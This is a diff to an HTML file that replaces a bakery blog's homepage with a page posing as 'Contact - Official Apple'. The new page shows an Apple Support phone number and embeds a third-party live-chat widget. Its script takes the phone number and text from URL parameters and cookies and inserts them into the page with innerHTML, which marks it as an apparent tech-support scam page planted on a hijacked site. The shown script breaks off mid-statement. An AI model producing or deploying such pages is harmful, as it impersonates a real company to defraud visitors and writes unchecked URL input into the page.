@@ -1,424 +1,384 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Larkmont Dough Atelier · artisan baking journal</title>
-  <!-- premium typography: ABC Ginto & Inter -->
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700&family=Ginto+North&display=swap" rel="stylesheet">
-  <style>
-    /* ----- reset & base ----- */
-    * { margin: 0; padding: 0; box-sizing: border-box; }
-    body {
-      background: #f9f5ee;
-      color: #1e1b17;
-      font-family: 'Inter', sans-serif;
-      line-height: 1.6;
-      padding: 2rem 1.5rem;
-    }
-    .container {
-      max-width: 1400px;
-      margin: 0 auto;
-    }
-    /* ----- brand identity: Larkmont Dough Atelier ----- */
-    :root {
-      --clay: #c47a5a;
-      --flour: #f2e3d5;
-      --dough: #e7d4c0;
-      --charcoal: #2b2520;
-      --warm-white: #fcf8f2;
-      --gold: #b8926b;
-      --sage: #a7b8a3;
-    }
-    a { text-decoration: none; color: inherit; }
-    img { max-width: 100%; display: block; }
-    /* ----- navigation (unique floating pill) ----- */
-    .nav-pill {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      background: rgba(255, 248, 242, 0.75);
-      backdrop-filter: blur(12px);
-      padding: 0.6rem 1.8rem;
-      border-radius: 80px;
-      border: 1px solid rgba(196, 122, 90, 0.25);
-      box-shadow: 0 12px 28px -8px rgba(43, 37, 32, 0.08);
-      margin-bottom: 3.5rem;
-      flex-wrap: wrap;
-    }
-    .logo {
-      font-family: 'Ginto North', 'Inter', sans-serif;
-      font-weight: 600;
-      font-size: 1.7rem;
-      letter-spacing: -0.02em;
-      color: var(--charcoal);
-      display: flex;
-      align-items: center;
-      gap: 0.4rem;
-    }
-    .logo span { color: var(--clay); font-weight: 300; }
-    .logo-icon {
-      display: inline-block;
-      width: 32px; height: 32px;
-      background: radial-gradient(circle at 30% 30%, #e7d4c0, #c47a5a);
-      border-radius: 40% 60% 40% 60% / 50% 40% 60% 50%;
-      margin-right: 6px;
-      box-shadow: inset 0 -2px 4px rgba(0,0,0,0.05);
-    }
-    .nav-links {
-      display: flex;
-      gap: 2.2rem;
-      font-weight: 500;
-      font-size: 0.95rem;
-      color: var(--charcoal);
-    }
-    .nav-links a { transition: color 0.2s; border-bottom: 2px solid transparent; padding-bottom: 4px; }
-    .nav-links a:hover { color: var(--clay); border-bottom-color: var(--clay); }
-    .nav-cta {
-      background: var(--charcoal);
-      color: var(--warm-white);
-      padding: 0.5rem 1.6rem;
-      border-radius: 40px;
-      font-weight: 600;
-      font-size: 0.9rem;
-      transition: 0.2s;
-      border: none;
-    }
-    .nav-cta:hover { background: var(--clay); color: #fff; }
-    /* ----- homepage architecture: "atelier spread" ----- */
-    /* section 1: editorial column + floating card */
-    .atelier-spread {
-      display: grid;
-      grid-template-columns: 1fr 1fr;
-      gap: 2.8rem;
-      margin-bottom: 4.5rem;
-      background: var(--warm-white);
-      border-radius: 48px 48px 48px 48px;
-      padding: 2.8rem 3.2rem;
-      box-shadow: 0 20px 40px -16px rgba(43, 37, 32, 0.12);
-    }
-    .spread-text h1 {
-      font-family: 'Ginto North', 'Inter', sans-serif;
-      font-size: 3.2rem;
-      font-weight: 500;
-      letter-spacing: -0.02em;
-      line-height: 1.1;
-      color: var(--charcoal);
-      margin-bottom: 1.2rem;
-    }
-    .spread-text h1 i { font-style: normal; color: var(--clay); }
-    .spread-text p {
-      font-size: 1.1rem;
-      color: #3f3832;
-      max-width: 85%;
-      margin-bottom: 2rem;
-    }
-    .spread-card {
-      background: var(--flour);
-      border-radius: 40px 8px 40px 8px;
-      padding: 2.2rem 2rem;
-      box-shadow: 8px 12px 24px -8px rgba(43, 37, 32, 0.08);
-      border: 1px solid rgba(255,255,240,0.6);
-    }
-    .spread-card .badge {
-      display: inline-block;
-      background: var(--clay);
-      color: #fff;
-      font-size: 0.7rem;
-      font-weight: 600;
-      padding: 0.2rem 1rem;
-      border-radius: 40px;
-      letter-spacing: 0.04em;
-      margin-bottom: 1rem;
-    }
-    .spread-card h3 { font-size: 1.6rem; font-weight: 600; margin-bottom: 0.8rem; }
-    .spread-card p { color: #2b2520; opacity: 0.8; }
-    .spread-card .author { margin-top: 1.2rem; font-size: 0.9rem; font-weight: 500; }
-    /* section 2: knowledge hub (grid with different cards) */
-    .knowledge-hub {
-      display: grid;
-      grid-template-columns: 2fr 1fr;
-      gap: 2rem;
-      margin-bottom: 4rem;
-    }
-    .hub-main {
-      background: #f2e3d5;
-      border-radius: 60px 20px 60px 20px;
-      padding: 2.2rem 2.5rem;
-      box-shadow: 0 12px 28px -10px rgba(43,37,32,0.06);
-    }
-    .hub-main h2 {
-      font-family: 'Ginto North', sans-serif;
-      font-weight: 500;
-      font-size: 2rem;
-      letter-spacing: -0.01em;
-      border-left: 6px solid var(--clay);
-      padding-left: 1rem;
-      margin-bottom: 2rem;
-    }
-    .hub-article {
-      display: flex;
-      gap: 1.8rem;
-      margin-bottom: 1.8rem;
-      padding-bottom: 1.8rem;
-      border-bottom: 1px dashed rgba(43,37,32,0.1);
-    }
-    .hub-article:last-child { border-bottom: 0; margin-bottom: 0; padding-bottom: 0; }
-    .hub-article .num {
-      font-size: 2.4rem;
-      font-weight: 300;
-      color: var(--clay);
-      line-height: 1;
-      min-width: 50px;
-    }
-    .hub-article h4 { font-weight: 600; font-size: 1.2rem; margin-bottom: 0.2rem; }
-    .hub-article p { font-size: 0.95rem; opacity: 0.8; }
-    .hub-side {
-      background: #fffcf7;
-      border-radius: 30px 60px 30px 60px;
-      padding: 2rem 1.8rem;
-      box-shadow: 0 8px 20px rgba(43,37,32,0.04);
-      border: 1px solid #ede3d8;
-    }
-    .hub-side .tip {
-      background: var(--sage);
-      color: #1e1b17;
-      padding: 0.8rem 1.2rem;
-      border-radius: 40px 8px 40px 8px;
-      font-weight: 500;
-      margin-bottom: 1.8rem;
-      font-size: 0.9rem;
-    }
-    .hub-side ul { list-style: none; }
-    .hub-side li {
-      padding: 0.8rem 0;
-      border-bottom: 1px solid #ede3d8;
-      font-weight: 400;
-      display: flex;
-      gap: 0.8rem;
-      align-items: baseline;
-    }
-    .hub-side li::before { content: "◆"; color: var(--clay); font-size: 0.7rem; }
-    /* section 3: timeline layout (unique) */
-    .timeline-feed {
-      display: grid;
-      grid-template-columns: 1fr 1fr 1fr;
-      gap: 2.2rem;
-      margin-bottom: 4rem;
-    }
-    .timeline-item {
-      background: #fffaf5;
-      border-radius: 100px 12px 100px 12px;
-      padding: 1.8rem 1.8rem 2.2rem;
-      transition: 0.25s ease;
-      box-shadow: 0 6px 14px rgba(43,37,32,0.02);
-      border: 1px solid #f1e4d8;
-    }
-    .timeline-item:hover { transform: translateY(-6px); box-shadow: 0 20px 28px -12px rgba(43,37,32,0.08); }
-    .timeline-item .date {
-      font-size: 0.8rem;
-      text-transform: uppercase;
-      letter-spacing: 0.08em;
-      color: var(--clay);
-      font-weight: 600;
-    }
-    .timeline-item h3 { font-size: 1.4rem; margin: 0.6rem 0 0.5rem; font-weight: 600; }
-    .timeline-item .excerpt { font-size: 0.95rem; opacity: 0.8; }
-    .timeline-item .meta { display: flex; gap: 1.2rem; margin-top: 1.2rem; font-size: 0.8rem; }
-    /* section 4: split screen (storytelling) */
-    .split-story {
-      display: grid;
-      grid-template-columns: 1.2fr 0.8fr;
-      gap: 2rem;
-      background: var(--charcoal);
-      border-radius: 80px 20px 80px 20px;
-      padding: 2.8rem 3.5rem;
-      margin-bottom: 4rem;
-      color: #f2e3d5;
-    }
-    .split-story h2 {
-      font-family: 'Ginto North', sans-serif;
-      font-weight: 400;
-      font-size: 2.6rem;
-      line-height: 1.2;
-      color: var(--warm-white);
-    }
-    .split-story h2 span { color: var(--gold); }
-    .split-story p { opacity: 0.75; margin-top: 0.8rem; max-width: 80%; }
-    .split-story .stat {
-      background: rgba(255,248,242,0.06);
-      border-radius: 60px 12px 60px 12px;
-      padding: 1.6rem 1.8rem;
-      backdrop-filter: blur(2px);
-      border: 1px solid rgba(255,248,242,0.08);
-    }
-    .split-story .stat strong { font-size: 2.2rem; font-weight: 400; color: var(--gold); display: block; }
-    /* footer (unique) */
-    .footer-atelier {
-      margin-top: 4rem;
-      padding: 3rem 0 1.5rem;
-      border-top: 2px solid rgba(196,122,90,0.2);
-      display: grid;
-      grid-template-columns: 2fr 1fr 1fr 1fr;
-      gap: 2.5rem;
-      font-size: 0.9rem;
-    }
-    .footer-atelier .brand-foot { font-family: 'Ginto North', sans-serif; font-size: 1.5rem; }
-    .footer-atelier .brand-foot span { color: var(--clay); }
-    .footer-atelier .col h5 { font-weight: 600; margin-bottom: 1rem; text-transform: uppercase; letter-spacing: 0.04em; font-size: 0.7rem; color: var(--clay); }
-    .footer-atelier .col a { display: block; margin-bottom: 0.5rem; opacity: 0.7; transition: 0.2s; }
-    .footer-atelier .col a:hover { opacity: 1; color: var(--clay); }
-    .footer-bottom { text-align: center; padding-top: 2.5rem; opacity: 0.4; font-size: 0.8rem; border-top: 1px solid rgba(43,37,32,0.06); margin-top: 2rem; }
-    /* responsive */
-    @media (max-width: 900px) {
-      .atelier-spread { grid-template-columns: 1fr; padding: 2rem; }
-      .knowledge-hub { grid-template-columns: 1fr; }
-      .timeline-feed { grid-template-columns: 1fr; }
-      .split-story { grid-template-columns: 1fr; padding: 2rem; }
-      .footer-atelier { grid-template-columns: 1fr 1fr; }
-      .nav-links { gap: 1rem; flex-wrap: wrap; }
-    }
-    @media (max-width: 600px) {
-      .nav-pill { flex-direction: column; align-items: stretch; gap: 0.8rem; }
-      .footer-atelier { grid-template-columns: 1fr; }
-    }
-    /* extra unique touches */
-    .border-clay { border-color: var(--clay); }
-    .shadow-flour { box-shadow: 12px 12px 0 -2px var(--flour); }
-    .rotate-1 { transform: rotate(-0.5deg); }
-    .rotate-2 { transform: rotate(0.8deg); }
-  </style>
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
+
+	<!-- Privacy-friendly analytics by Plausible -->
+<script async src="https://plausible.io/js/pa-i70rd6_Xhib8fTZSYlyl4.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
+</script>
+
+<script>
+  const domain = window.location.hostname;
+  const s = document.createElement("script");
+  s.defer = true;
+  s.setAttribute("data-domain", domain);
+  s.src = "https://plausible.io/js/script.js";
+  document.head.appendChild(s);
+</script><meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta http-equiv="cache-control" content="max-age=3600">
+    <title>Contact - Official Apple</title>
+    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+    <link rel="stylesheet" href="css/Base.css" type="text/css">
+    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+    <script async="" src="https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t" charset="UTF-8" crossorigin="*"></script><script src="js/text_tel.js"></script>
+
 </head>
+
 <body>
-<div class="container">
+    <div id="result"></div>
+    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+    <nav id="ac-globalnav" class="no-js">
+        <div class="ac-gn-content">
+            <ul class="ac-gn-header">
+                <li class="ac-gn-item ac-gn-menuicon">
+                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+					 </span>
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+					 </span>
+				 </label>
+                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
+                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <ul class="ac-gn-list">
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+                    <a class="ac-gn-link ac-gn-link-mac" href="#">
+					 <span class="ac-gn-link-text">Mac </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
+					 <span class="ac-gn-link-text">iPad </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
+					 <span class="ac-gn-link-text">iPhone </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+                    <a class="ac-gn-link ac-gn-link-watch" href="#">
+					 <span class="ac-gn-link-text">Watch </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+                    <a class="ac-gn-link ac-gn-link-tv" href="#">
+					 <span class="ac-gn-link-text">TV </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+                    <a class="ac-gn-link ac-gn-link-music" href="#">
+					 <span class="ac-gn-link-text">Music </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+                    <a class="ac-gn-link ac-gn-link-support" href="#">
+					 <span class="ac-gn-link-text">Support </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+                    <a class="ac-gn-link ac-gn-link-search" href="#">
+					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+					 <span class="ac-gn-link-text">Shopping Bag </span>
+					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+                <div class="ac-gn-searchview-content">
+                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+                        <div class="ac-gn-searchform-wrapper">
+                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
+                        </div>
+                    </form>
+                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+                </div>
+                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+					 <span class="ac-gn-searchview-close-wrapper">
+						 <span class="ac-gn-searchview-close-left"></span>
+						 <span class="ac-gn-searchview-close-right"></span>
+					 </span>
+			 </button>
+            </aside>
+            <aside class="ac-gn-bagview">
+                <div class="ac-gn-bagview-scrim">
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+                </div>
+                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+                </div>
+            </aside>
+        </div>
+    </nav>
+    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
 
-  <!-- navigation (floating pill) -->
-  <nav class="nav-pill">
-    <div class="logo">
-      <span class="logo-icon"></span> Larkmont<span>Dough</span>
-    </div>
-    <div class="nav-links">
-      <li><a href="index.html">Home</a></li>
-                    <li><a href="about.html">About</a></li>
-                    <li><a href="contact.html">Contact</a></li>
-                    <li><a href="terms.html">Terms Of Privacy</a></li>
-                    <li><a href="privacy.html">Privacy Policy</a></li>
-					<li><a href="cookies.html">Cookies Policy</a></li>
-					 <li><a href="categories.html">CATEGORIES</a></li>
-					<li><a href="disclamier.html">DISCLAMIER</a></li>
-  </nav>
+    <div class="main">
+        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+            <div class="ac-ln-wrapper">
+                <div class="ac-ln-background"></div>
+                <div class="ac-ln-content">
+                    <span class="ac-ln-title">
+                       <a href="#">Apple Support +1-877-481-3386 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+					 </span>
+                    <div class="ac-ln-menu">
+                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
+                        <div class="ac-ln-menu-tray">
+                            <ul class="ac-ln-menu-items">
+                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                                </li>
+                            </ul>
+                        </div>
+                        <div class="ac-ln-actions">
+                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
+							 </label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </nav>
+        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+            <div class="row">
+                <div class="column large-12 medium-12 small-12">
+                    <div class="as-banner-cont">
+                        <div class="as-banner-image as-banner-image--top">
+                            <style type="text/css">
+                                .as-banner-image.as-banner-image--top {
+                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
+                                }
 
-  <!-- homepage: atelier spread (hero + card) -->
-  <section class="atelier-spread">
-    <div class="spread-text">
-      <h1>the <i>ferment</i> of craft ·<br> bread as <i>culture</i></h1>
-      <p>Exploring the deep science and slow artistry of naturally leavened dough. A journal for bakers who chase nuance.</p>
-      <div style="display: flex; gap: 1.2rem; margin-top: 1.8rem;">
-        <span style="background: #e7d4c0; padding: 0.3rem 1.2rem; border-radius: 40px; font-size:0.8rem;">#sourdough</span>
-        <span style="background: #e7d4c0; padding: 0.3rem 1.2rem; border-radius: 40px; font-size:0.8rem;">#hydration</span>
-        <span style="background: #e7d4c0; padding: 0.3rem 1.2rem; border-radius: 40px; font-size:0.8rem;">#laminating</span>
-      </div>
-    </div>
-    <div class="spread-card">
-      <div class="badge">featured · long read</div>
-      <h3>the hydration equation: flour, water, and the alchemy of gluten</h3>
-      <p>How varying hydration transforms crumb structure, oven spring, and flavour depth. A technical deep dive with practical tables.</p>
-      <div class="author">by Margo Helms · 12 min read</div>
-      <div style="margin-top: 1.5rem; background: white; border-radius: 100px; padding: 0.8rem 1.2rem; color: var(--charcoal); font-weight: 500; border:1px solid #e7d4c0;">→ read the full guide</div>
-    </div>
-  </section>
+                                .as-banner-image.as-banner-image--top:before {
+                                    content: "";
+                                    display: block;
+                                }
 
-  <!-- knowledge hub (grid) -->
-  <section class="knowledge-hub">
-    <div class="hub-main">
-      <h2>⎔ milling & fermentation</h2>
-      <div class="hub-article">
-        <span class="num">01</span>
-        <div><h4>whole grain extraction rates</h4><p>Why fine milling changes absorption and enzyme activity. A comparison of roller vs. stone.</p></div>
-      </div>
-      <div class="hub-article">
-        <span class="num">02</span>
-        <div><h4>levain build: three-stage vs. one-stage</h4><p>Flavour profiles, acidity, and timing. Which method suits your schedule?</p></div>
-      </div>
-      <div class="hub-article">
-        <span class="num">03</span>
-        <div><h4>autolyse: the hidden rest</h4><p>Extending autolyse to 4 hours – effects on extensibility and crust colour.</p></div>
-      </div>
+                                @media only screen and (max-width: 735px) {
+                                    .as-banner-image.as-banner-image--top {
+                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                                    }
+                                }
+                            </style>
+                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+                        </div>
+                    </div>
+                    <div class="as-banner-content">
+                        <div class="pageTitle  ">
+                            <h1 class="pageTitle-heading">Apple Support </h1>
+                            <p class="pageTitle-intro js_setTextBlock">
+                        </p></div>
+                        <div class="sectionTitle sectionTitleBlock">
+                            <h2 class="sectionTitle-heading"></h2>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
     </div>
-    <div class="hub-side">
-      <div class="tip">⏳ baker’s tip: dough temperature</div>
-      <ul>
-        <li>Desired dough temp (DDT) = 24–26°C</li>
-        <li>Water temperature adjustment formula</li>
-        <li>Use a thermapen for accuracy</li>
-        <li>Ambient vs. flour temperature</li>
-      </ul>
-      <div style="background: #f2e3d5; border-radius: 20px 4px 20px 4px; padding: 1rem; margin-top: 1.8rem; font-size:0.9rem;">
-        <strong>mistake:</strong> over‑fermenting leads to weak gluten. Monitor pH.
-      </div>
-    </div>
-  </section>
 
-  <!-- timeline layout (cards) -->
-  <section class="timeline-feed">
-    <div class="timeline-item">
-      <div class="date">july 12, 2026</div>
-      <h3>scoring patterns & oven bloom</h3>
-      <div class="excerpt">How the angle of your lame affects ear formation. A visual guide to tension release.</div>
-      <div class="meta"><span>📖 8 min</span> <span>✦ advanced</span></div>
-    </div>
-    <div class="timeline-item" style="background: #fcf8f2;">
-      <div class="date">july 9, 2026</div>
-      <h3>preferments: poolish vs. biga</h3>
-      <div class="excerpt">Flavour and texture differences, plus a side‑by‑side fermentation timeline.</div>
-      <div class="meta"><span>📖 11 min</span> <span>✦ intermediate</span></div>
-    </div>
-    <div class="timeline-item" style="background: #f2e3d5;">
-      <div class="date">july 4, 2026</div>
-      <h3>steam injection in home ovens</h3>
-      <div class="excerpt">Lava rocks, cast iron, and Dutch ovens – the science of crust crispness.</div>
-      <div class="meta"><span>📖 6 min</span> <span>✦ pro</span></div>
-    </div>
-  </section>
+    <footer id="ac-globalfooter" class="no-js">
+        <div class="ac-gf-content">
+            <section class="ac-gf-footer">
+                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+                </div>
+                <div class="ac-gf-footer-locale">
+                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+					States </a>
+                </div>
+                <div class="ac-gf-footer-legal">
+                    <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+						Apple </a></div>
+                </div>
+                <meta content="Apple" property="name">
+                <meta content="+1-877-481-3386
+			 " property="telephone">
+            </section>
+        </div>
+    </footer>
 
-  <!-- split story + stat -->
-  <section class="split-story">
-    <div>
-      <h2>the <span>Larkmont</span> method ·<br> slow bread, deep flavour</h2>
-      <p>We believe in long fermentation, high extraction flours, and the quiet intelligence of wild yeast. Every loaf tells a story of place.</p>
-      <div style="display: flex; gap: 2rem; margin-top: 2rem;">
-        <div><strong style="color: #b8926b; font-size:1.8rem;">87%</strong><br>hydration ceiling</div>
-        <div><strong style="color: #b8926b; font-size:1.8rem;">48h</strong><br>cold retard</div>
-      </div>
-    </div>
-    <div class="stat">
-      <strong>+32%</strong> <span style="opacity:0.8;">increase in flavour complexity when using fresh‑milled flour</span>
-      <div style="margin-top: 1.2rem; background: rgba(255,248,242,0.1); border-radius: 40px; padding: 0.4rem 1rem; display: inline-block;">based on 2025 trial</div>
-    </div>
-  </section>
 
-  <!-- extra: FAQ & resources (inline) -->
-  <div style="display: flex; flex-wrap: wrap; gap: 2.5rem; margin-bottom: 3rem; background: #fcf8f2; padding: 2rem 2.5rem; border-radius: 100px 12px 100px 12px;">
-    <div style="flex:1;"><h4 style="font-weight:600; font-size:1.1rem;">❓ frequent questions</h4>
-      <p style="font-size:0.9rem; opacity:0.7;">How to maintain starter at 70°F? · Why is my crust pale? · Can I use whole rye?</p>
-    </div>
-    <div style="flex:1;"><h4 style="font-weight:600; font-size:1.1rem;">📚 resources</h4>
-      <p style="font-size:0.9rem; opacity:0.7;">Milling guide · Hydration calculator · Starter schedule · Glossary</p>
-    </div>
-  </div>
 
-  <!-- footer (handcrafted) -->
-  <footer class="footer-atelier">
-    <div class="brand-foot">Larkmont<span>Dough</span> <span style="font-size:0.9rem; font-family:'Inter'; display:block; opacity:0.5; font-weight:300;">atelier · est. 2023</span></div>
-    <div class="col"><h5>journal</h5><a href="#">latest</a><a href="#">archive</a><a href="#">authors</a><a href="#">topics</a></div>
-    <div class="col"><h5>info</h5><a href="#">about</a><a href="#">editorial policy</a><a href="#">contact</a><a href="#">privacy</a></div>
-    <div class="col"><h5>legal</h5><a href="#">terms</a><a href="#">cookies</a><a href="#">disclaimer</a><a href="#">sitemap</a></div>
-  </footer>
-  <div class="footer-bottom">© 2026 Larkmont Dough Atelier · all content is artisan · crafted with flour and code</div>
+    <script src="js/jquery-1.12.0.min.js"></script>
+    <script>
+        function getURLParameter(name) {
+            return decodeURI(
+                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+            );
+        };
+        var cookieHelper = {
+            defParams: {
+                path: "/",
+                domain: "." + window.location.host.replace(/:\d+/, "")
+            },
+            set: function(a, d, c) {
+                c = c || {};
+                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+                b = c.expires;
+                if ("number" == typeof b && b) {
+                    var e = new Date;
+                    e.setTime(e.getTime() + 1E3 * b);
+                    b = c.expires = e
+                }
+                b && b.toUTCString && (c.expires = b.toUTCString());
+                d = encodeURIComponent(d);
+                a = a + "=" + d;
+                for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
+                document.cookie = a
+            },
+            get: function(a) {
+                return (a = document.cookie.match(new RegExp("(?:^|; )" + a.replace(/([\.$?*|{}\(\)\[\]\\\/\+^])/g, "\\$1") + "=([^;]*)"))) ? decodeURIComponent(a[1]) : void 0
+            },
+            del: function(a) {
+                this.set(a, null, {
+                    expires: -1
+                })
+            }
+        };
 
-  <!-- hidden pages: all linked in footer / nav (already covered) -->
-</div>
-</body>
-</html>
+
+        var userAgent = window.navigator.userAgent.toLowerCase(),
+            ios = /iphone|ipod|ipad/.test(userAgent);
+
+        function parseURL(url) {
+            var a = document.createElement('a');
+            a.href = url;
+            return a.hostname.replace('www.', '');
+        };
+
+        function getPar(name) {
+            var url = window.location.href;
+            name = name.replace(/[\[\]]/g, "\\$&");
+            var regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)"),
+                results = regex.exec(url);
+            if (!results) return null;
+            if (!results[2]) return '';
+            return decodeURIComponent(results[2].replace(/\+/g, " "));
+        };
+
+        window.number = getPar('phone');
+
+        window.number = (window.number ? window.number : '+1-877-481-3386');
+
+        window.device = 'iPhone';
+        window.refef = parseURL(document.referrer);
+
+        if (ios) {
+
+            if (/iphone/.test(userAgent)) {
+                window.device = 'iPhone';
+            }
+
+            if (/ipad/.test(userAgent)) {
+                window.device = 'iPad';
+            }
+
+            if (/ipod/.test(userAgent)) {
+                window.device = 'iPod';
+            }
+        }
+
+        var text = cookieHelper.get('textSetBl');
+        var phone = cookieHelper.get('phoneSetBl');
+
+        function getText() {
+            var str = window.defaultText;
+
+            for (var d in window.text) {
+                if (window.refef.indexOf(d) != -1) {
+                    str = window.text[d];
+                }
+            }
+            //var str = window.text[window.refef]?window.text[window.refef]:window.defaultText;
+            return str.replace('|%model%|', window.device).replace('|%ref%|', window.refef);
+        }
+
+
+        if (!phone) {
+            phone = getURLParameter('phone');
+        }
+        if (!text) {
+            text = getURLParameter('text');
+        }
+
+        var sText = document.querySelectorAll('.js_setTextBlock');
+        for (var t = 0; t < sText.length; t++) {
+            sText[t].innerHTML = getText();
+        }
+        var sPhone = document.querySelectorAll('.js_setPhoneBlock');
